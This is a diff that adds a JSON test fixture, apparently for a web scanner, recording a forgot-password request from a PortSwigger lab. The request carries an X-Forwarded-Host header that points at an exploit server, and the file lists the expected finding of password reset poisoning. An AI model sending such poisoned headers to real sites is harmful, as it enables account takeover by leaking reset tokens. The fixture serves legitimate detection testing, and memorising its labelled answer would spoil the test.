@@ -1,0 +1,30 @@
+{
+  "id": "RESET-V002",
+  "family": "password_reset",
+  "label": "vulnerable",
+  "reference": "PortSwigger lab: Password reset poisoning via middleware",
+  "description": "Forgot-password request with X-Forwarded-Host set to an exploit server",
+  "transaction": {
+    "request": {
+      "method": "POST",
+      "url": "http://lab.local/forgot-password",
+      "headers": {
+        "Host": "lab.local",
+        "X-Forwarded-Host": "exploit-server.net",
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "username=carlos",
+      "parameters": {
+        "username": "carlos"
+      }
+    },
+    "response": {
+      "status_code": 200,
+      "headers": {},
+      "body": "<p>Please check your email for a reset password link.</p>"
+    }
+  },
+  "expected": [
+    "Password reset poisoning via host header (unverified)"
+  ]
+}
